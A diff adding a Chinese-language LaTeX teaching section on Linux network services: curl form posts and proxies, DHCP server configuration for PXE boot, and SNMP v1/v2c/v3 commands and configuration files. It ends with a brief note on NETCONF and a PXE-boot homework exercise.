+      \begin{verbatim}
+$ curl -X POST -d "name=John&role=CEO" https://example.com
+      \end{verbatim}
+    \item -X POST -F, -{}-form，html 的 form\\
+      \begin{itemize}
+        \item 上傳檔案\\
+          \begin{verbatim}
+$ curl -X POST -F "photo@/path/to/photo.jpg" \
+      https://example.com/upload.cgi
+          \end{verbatim}
+          photo 是 form 裡面的名字
+        \item 丟 key-value\\
+          \begin{verbatim}
+$ curl -X POST -F name=John -F role=CEO https://example.com
+          \end{verbatim}
+      \end{itemize}
+  \end{itemize}
+
+  使用 -x, -{}-proxy 指定 proxy server
+  \begin{verbatim}
+$ curl --proxy http://proxy.example.com https://example.com
+  \end{verbatim}
+  前面使用的 cert, header ... 等都只要加 proxy 就可以使用，例如
+  \begin{verbatim}
+$ curl --proxy-header "User-Agent: surprise" \
+    -x http://proxy.example.com https://example.com
+$ curl --proxy-insecure -x http://proxy.example.com https://example.com
+  \end{verbatim}
+
+  \subsection{DHCP}
+  DHCPD 提供一個 LAN 上host的動態IP，他會以自身IP 0.0.0.0 發出一個
+  255.255.255.255 的 ip broadcast，藏著 DHCPDISCOVER 的訊息在裏面，而通常
+  layer 2 也會轉成 ff:ff:ff:ff:ff:ff 的 broadcast 所以在broadcast domain
+  下的通通會接到，而VLAN 是一個broadcast domain, 所以不同 vlan 可以隔開，
+  他是BOOTP的延伸，BOOTP RFC951 用來取代RARP，因為RARP只是 layer 2的而已
+  已經有TFTP boot file，有relay agent
+  UDP為transport layer, 只能用在ipv4
+  \\\\
+  DHCP比BOOTP提供更多的資訊來設定client的configuration，也使用port 67
+  跟 68 來溝通，跟BOOTP一樣如果要跨LAN的管理，必須在switch/brdige上設定
+  dhcp helper 或 relay，通常 DHCPD 都能回應 BOOTP 的 client 要求。一直到
+  現在DHCP都還在發展新的option的parameters。
+
+  \subsubsection{DHCP server}
+  configuration 檔 dhcpd.conf， 其中簡單的設定觀念
+  \begin{itemize}
+    \item 全域設定(global parameters)
+    \item subnet/group設定
+    \item statement設定 : 在dhcpd.conf內的設定，包含parameter(真正設定的參數)與declaration（描述topology像subnet, sharenet)。man dhcpd.conf
+    \item DHCP option設定 : 有些設定必須以option這個statment起始的，man dhcp-options。
+    \item dhcpd.conf裡面允許一些運算來作動態的configuration, man dhcp-eval
+  \end{itemize}
+  典型的dhcpd.conf
+  \begin{verbatim}
+next-server 10.18.10.11;
+filename "/pxelinux.0";
+option domain-name "nbv.cisco.com";
+option domain-name-servers 192.188.1.3;
+option routers = packet(24,4);
+
+subnet 10.37.240.0 netmask 255.255.255.0 {
+        range 10.37.240.128 10.37.240.254;
+}
+
+host gyoza {
+        hardware ethernet 52:54:12:34:56:78
+        fixed-address 10.37.240.10
+}
+  \end{verbatim}
+  其中重要的有
+  \begin{itemize}
+    \item next-server 10.2.1.100 是 bootstrap file 的tftp server 所在
+    \item filename "/pxelinux.0" 是 bootstrap file
+    \item range 是設定給予的ip range, 也就是說 dhcpd 自己內部會maintain
+      很多張table看哪些已經lease出去。
+    \item option root-path "10.0.2.15:/nfsroot" ：nfs 檔案當成 root 的所在
+    \item option domain-name "gyoza.com"
+    \item option domain-name-servers 192.168.1.253
+    \item option routers 10.0.2.1
+    \item option nis-domain "gyoza.net"
+    \item option nis-servers 10.11.11.100
+  \end{itemize}
+  在這裡面，用上packet這個運算，表示從傳送過來的packet裡面中提取router
+  的部份，這樣設定不用設死，可以很方便給不同subnet使用。
+  還有如果是text形式的就要quote ""，但是像ip address，其實是4bytes integer，
+  所以ip address不用quote
+
+  \subsection{DNS}
+
+  \subsubsection{bind9}
+
+  \subsubsection{dynamic DNS}
+  DHCP 可以跟 DNS 合起來設定動態的 host name 給 client，不過這個要 DNS 有支
+  援才行，新的 BIND9 以後都有支援。
+
+  \subsection{SNMP/netconf}
+  SNMP 是很多傳統網管得知 device 資訊的工具，即使現在很多 device 提供新的
+  REST API 等 query 的工具，但由於長久以來傳統網管用 snmp 寫了很多工具了，所以
+  snmp 還是很多人的首選，在 embedded 系統中，很多機關，銀行，政府單位還是要求
+  SNMP。Linux 的 snmp server 主要是 netsnmp 這個 project，
+  snmp 組成觀念主要是
+  \begin{itemize}
+    \item MIB ( Management Information Base )\\
+      資料結構集合，所以有類似struct, string, integer, float ...等等這種定
+      義，目前定義使用語言稱為 SMI, 是 ASN.1 的變種子集合。
+    \item OID (Object Identfier)\\
+      每個資料的get / set id, 像這樣 1.3.6.1.4.1.5518.1.5.47 就是一連串的數
+      字表示，每個 MIB 裏面就是很多的 object 定義，然後每個 object 都會賦與
+      一個oid, server / client 就用這些 OID 來設定與得到資料。目前公有的 OID
+      是必須跟ITU 與 ISO 組織註冊的，所以整個 OID 也像是 tree 一樣（說穿了所
+      有的資料就是都長這樣，只不過不同組織定義與使用描述語言格式不同而已,
+      x509...)。可以看已有的 \href{http://www.ieee802.org/1/pages/MIBS.html}
+      {IEEE 定義 MIB}, 或私有的 OID 可以自己定義。
+    \item AgentX\\
+      MIB OID 可以是有階層樹狀，所以每顆子樹都可以由一個 subagent daemon 負
+      責資料的設定與擷取，與 snmp 主 daemon (master agent) 溝通的的protocol
+      為agentx。
+    \item Network management station (NMS)\\
+      這是client，通常就是網管的管理介面軟體跑的地方。
+  \end{itemize}
+  SNMP 的版本目前
+  \begin{itemize}
+    \item snmp v1 最原始的snmp, 就是定義　PDU, 還有5個命令，GetRequest,
+      SetRequest, GetNextRequest, Response, Trap
+    \item snmp v2c v2 多加了GetBulkRequest InformRequest 命令，最重要是嘗試解決
+      v1 的 security 問題，但都不行，最後 2c 算是工業標準，還是繼續用 community
+      的方法。
+      \\\\
+      community 是 v1 與 v2c 的 authentication password 的稱呼別名，但他是
+      clear text 的所以很不安全。不過他有 ACL 設定，例如 rocommunity, 是 read
+      only 而已。
+    \item snmp v3 多了security issue 與 administration 解決的定義。
+      \begin{itemize}
+        \item engineID 每個 snmp 實體必須有一個 ID，用來識別 snmp 實體。這類似
+          layer2 的 discovery protocol。
+        \item contextName 每個 agent daemon 可能負責某些MIB的資料存取，但
+          MIB 也有可能隨時間變化的，context 是 v3 給 agent 區別相同 MIB 但
+          不同版本的資料存取，在目前net-snmp snmpd裏面的支援 MIB 都只有內定的
+          ""，空字串context而已，他不是一種動態可變的變數，而是實作 agent 時，
+          就要在 agent 內註冊有幾種 MIB 版本(context)可以支援。
+      \end{itemize}
+      v3 定義了所謂的 security Model 分類
+      \begin{itemize}
+        \item TSM 使用已有的SSH, TLS做為底層security protocol, 參數給使用
+          TLS (像http使用 TLS 的snmp over TLS) 的方法
+        \item USM 參數給使用 USM (user based security model, 原始snmp支援
+          模式)的方法，必須建立使用者 user 的方法，以下所說方法都是相對於
+          USM的。
+          \begin{itemize}
+            \item securityLevel 三種 noAuthNoPriv | authNoPriv | authPriv
+            \item authProtocol (MD5 | SHA)
+            \item authPassword 這是一個字串用來authenticate SNMPv3 messages.
+            \item privateProtocol (\verb=CBC_DES= | \verb=CFB_AES_128=)
+            \item privatePassword 這是一個字串用來encrypted SNMPv3 messages.
+          \end{itemize}
+      \end{itemize}
+  \end{itemize}
+  主要操作觀念就是
+  \begin{itemize}
+    \item get : 得資料
+    \item set : 設定
+    \item trap (notification) : 發生問題時，做什麼事。但 v1 只有定義 trap,
+      v2 多了一個叫 inform 或者 notification 的類似 trap 的 event，兩者
+      pdu 不太一樣。
+  \end{itemize}
+  net-snmp 是 opensource的實作，debian 的 package 為 snmpd 與 snmp， snmpd
+  目前為 master agent daemon，他可以跟其他 daemon 用 agentX 溝通回應
+  client 的要求。
+  \\\\
+  目前所有命令相同的選項在 man snmpcmd，要注意的就是 v1v2 與 v3 的差異。
+  \begin{verbatim}
+$ snmpget -v2c -c <community name> <ip addr> <OID>
+$ snmpget -v2c -c mypublic 171.71.35.78 1.3.6.1.6.3.10.2.1.1.0
+
+$ snmpset -v2c -c <community name> <ip addr> <OID>
+$ snmpset -v2c -c mypublic 171.71.35.78 1.3.6.1.6.3.10.2.1.1.0 s "jus here"
+  \end{verbatim}
+  對171.71.35.78 發出 linkDown 的 notification， 並且寫入一個 just here 的字
+  串到 sysLocation.0 用 snmptrap 命令
+  \begin{verbatim}
+$ snmptrap -v 2c -c public 171.71.35.78  '' \
+    IF-MIB::linkDown SNMPv2-MIB::sysLocation.0 \\
+    s "just here"
+  \end{verbatim}
+
+  掃出所有 ifAdminStatus 下的資料結構定義
+  \begin{verbatim}
+$ snmpwalk -v2c -c public 172.23.232.32 ifAdminStatus
+$ snmpwalk -v3 -u cyril  -l authPriv -a SHA -A "Sfish123" -n snmp\
+      -e 00444444444455 -x DES -X "mypassword" 10.0.2.15 ifAdminStatus
+  \end{verbatim}
+  最後 v3 的例子是這個 engine ID 是一連串大於 5 個字以上的數字， 其中 OID 可以
+  用直接的數值 1.3.6.45.200.32.6 這樣，也可以用 MIB 資料裏面的名字，例如
+  IF-MIB::ifAdminStatus，可以去grep /usr/share/snmp/mibs 下的檔案, set,
+  trap 中設定的值有 data type 的問題，例如s 表示string
+  \begin{verbatim}
+$ snmpset -h |& tail -4
+  \end{verbatim}
+  data type - 可能是 i, u, t, a, o, s, x, d, n 
+  \begin{itemize}
+    \item i: INTEGER
+    \item u: unsigned INTEGER,
+    \item t: TIMETICKS
+    \item a: IPADDRESS
+    \item o: OBJID
+    \item s: STRING
+    \item x: HEX STRING
+    \item d: DECIMAL STRING
+    \item U: unsigned int64
+    \item I: signed int64
+    \item F: float
+    \item D: double
+  \end{itemize}
+  \subsubsection{snmp.conf}
+  所有 client <snmpcmd>，snmpset, snmpget, snmpwalk, snmptrap ... 的
+  configuration 檔在 snmp.conf， 一些範例如下
+  \\\\
+  加上自己的 MIB，可以用文字形式參照 OID， 這個等於 snmpcmd 裏面的 -M 加上
+  整個 dir，整組 mib，
+  \begin{verbatim}
+mibdirs +/usr/share/snmp/mibs/mymibs:/usr/share/snmp/mibs/myanothermibs
+  \end{verbatim}
+  這個等於是 <snmpcmd> 裏面的 -m 加上某個特定 mib，例如
+  \begin{verbatim}
+mibs +ALL:CISCO-VLAN-MEMBERSHIP-MIB
+  \end{verbatim}
+
+  \subsubsection{snmpd.conf}
+  server 方面用 snmpd.conf ，可以定義一個叫 systemonly 的 view, 從
+  1.3.6.1.2.1.1 下面所有的資料結構，不定義的話也可以。
+  \begin{verbatim}
+view systemonly included  .1.3.6.1.2.1.1
+  \end{verbatim}
+  設定 public 是個 readonly 的 community 可以讀 systemonly 這個 view 下所有
+  資料結構，不定義 view 的話也可以，內定就是所有的資料。
+  \begin{verbatim}
+rocommunity public  default -V systemonly
+  \end{verbatim}
+  rocommunity 與 rwcommunity 的另一種寫法，authCommunity read mycommunity
+  或者 authCommunity read,write mycommunity
+  \begin{verbatim}
+authCommunity read public
+  \end{verbatim}
+  表示這個 snmpd 是個 master agent
+  \begin{verbatim}
+master          agentx
+  \end{verbatim}
+  對於 v3 的使用跟 v1, v2 有點類似， v1, v2 使用 rocommunity, rwcommunity 跟
+  view 的對應，或者不需要 -V 的view 設定， v3 使用 rouser, rwuser 跟 view 的
+  對應，並且要 engineID myEID 這個 netsnmp 的 engineID，基本上是由他自動產生
+  的， 本來我們可以不去變他，netsnmp 就自動儘量給我們一個獨一無二的 id，或者
+  可以給一個文字字串他會自動幫我們從新產生一個 Hex (但無法直接用 Hex 字串設定)
+  ， 或者用 engineIDType 1 表示用 Ipv4, 2 表示用 Ipv6, 3 表示用 MAC 幫我們算
+  一個。 總之，這個可以不用去設就會自然有一個，.1.3.6.1.6.3.10.2.1.1.0　是他
+  藏在系統中的 OID。
+  \\\\
+  其中 v3user 是 uid，alibuda 是 password， 跟前面authCommunity一樣意思。
+  \begin{verbatim}
+createUser v3user MD5 alibuda AES
+rouser v3user
+authUser read v3user
+  \end{verbatim}
+
+  \subsubsection{snmptrapd.conf}
+  snmptrapd.conf 是用在 trap 的設定
+  \begin{verbatim}
+authCommunity log,execute,net mypublic
+  \end{verbatim}
+  表示 mypublic 這個 user (community) 能夠對 snmptrapd 發一個trap (v1),
+  notification (v2c)，
+  \begin{verbatim}
+traphandle default /usr/bin/traptoemail -s smtp.example.org foobar@example.org
+  \end{verbatim}
+  表示上面的 execute 發生時，會來執行的程式 traptoemail。
+  \begin{verbatim}
+forward default 10.100.101.102
+  \end{verbatim}
+  表示可以再 forward trap 到 default 10.100.101.102 機器上去。
+  \\\\
+  snmptrapd.conf 對於 v3 的使用一樣，最簡單就只需要兩個設定
+  \begin{verbatim}
+createUser -e 0000000900000603090EA5BD v3user MD5 alibuda AES
+  \end{verbatim}
+  其中 v3user 是 uid，alibuda 是 password
+  \begin{verbatim}
+authUser log,execute,net v3user
+  \end{verbatim}
+  最後用命令 snmptrap 送 trap， 跟前面 authCommunity 一樣意思，接到 trap 做
+  特別動作，net 表示可以再往另一個發 trap (forward) 然後發一個 v3 trap，
+\begin{verbatim}
+$ snmptrap -v 3 -n "" -a MD5 -A alibuda -x AES -X alibuda \
+    -l authPriv -u v3user -e 0000000900000603090EA5BD localhost 0 linkUp.0
+\end{verbatim}
+  總之 v1, v2 snmpd 使用 view, rocommunity, rwcommunity, authCommunity
+  來定義 access control， v3 用 view, engineID, createUser, rouser, rwuser,
+  authUser 來定義 access control， 然後 snmptrapd.conf 的 authCommunity 與
+  authUser 有不一樣的 type。
+  \\\\
+  更複雜的 RFC2575, View-Based Access Control Model (VACM) 多了secret name 與
+  group的使用，其實上面的view 也是這VACM多定義的，只是前面先使用了，不管如何
+  USM的engineID, context與VACM的secret name, view, group, access只是提供使用
+  者更多access control的規劃與設計。
+  \begin{itemize}
+    \item com2sec 轉換community 到一個 security name。
+    \item group 轉換一個 security name 到一個 group。
+    \item access 定義 group 的 access。
+    \item authgroup 與authaccess 跟上面的 authCommunity 與 authUser 一樣的
+      意思，但只針對特定的group與access。
+  \end{itemize}
+  netsnmp 有一個 mib2c 的工具，這就是一種 model driven 工具，把 MIB 資料結構
+  語法轉成 C 語言的資料，並且產生需要的 get / set / trap callback function
+  框架，程式師就是實作這些邏輯，然後 snmpd 接到外部的 get / set / trap 就
+  會到程式師的code 中執行。
+
+  \subsubsection{netconf}
+  NETCONF 是另外一個用來做 configuration 的 protocol，使用 yang 這種語法來
+  描述資料結構 (不同於 ASN.1，太多描述語言但都是做資料結構描述，如 x.509 也是)
+  。主要是 SNMP 本意是 monitoring， 雖然他有 snmpset，但一開始不是拿來做遠端
+  configuration 用的。在 2002 \~{} 2006 間，IETF 小組根據 Juniper 的經驗另外
+  定義了 NETCONF。在當時 XML 正是非常紅的年代， 所以他們用了類似 web 丟
+  message 的想法，使用 XML 作為 protocol 的 message 使用，並且 security 層
+  就直接用TLS與SSH就好。
+  \\\\
+  XML的命令定義
+  \begin{itemize}
+    \item <get> Retrieve running configuration and device state information
+    \item <get-config> Retrieve all or part of a specified configuration
+      datastore
+    \item <edit-config> Edit a configuration datastore by creating, deleting,
+      merging or replacing content
+    \item <copy-config> Copy an entire configuration datastore to another
+      configuration datastore
+    \item <delete-config> Delete a configuration datastore
+    \item <lock> Lock an entire configuration datastore of a device
+    \item <unlock> Release a configuration datastore lock previously obtained
+      with the <lock> operation
+    \item <close-session> Request graceful termination of a NETCONF session
+    \item <kill-session> Force the termination of a NETCONF session
+  \end{itemize}
+  不管是哪種 library 與工具，都會提供一個 model 轉換語言的工具，如 yang2c,
+  yang2py 或者像 mib2c 這種工具，然後 library 都會有提供寫作 agent 與 server
+  的 API 以及存取資料所需的資料庫與 transcation 觀念的函式庫。
+
+\section{作業}
+\begin{itemize}
+  \item PXEBoot 是能遠端啟動作業系統方法，必須網卡上有 firmware 能夠
+    broadcast 要到 IP, boot 檔案，DHCP server 必須要設定 tftpboot 檔案，
+    syslinux/grub2 有 pxeboot loader，也有檔案存放規則，依照規定設立 DHCP
+    server, tftp server 讓 LAN 能 pxeboot 安裝，或 pxeboot 起來一個 live
+    Linux。
+\end{itemize}
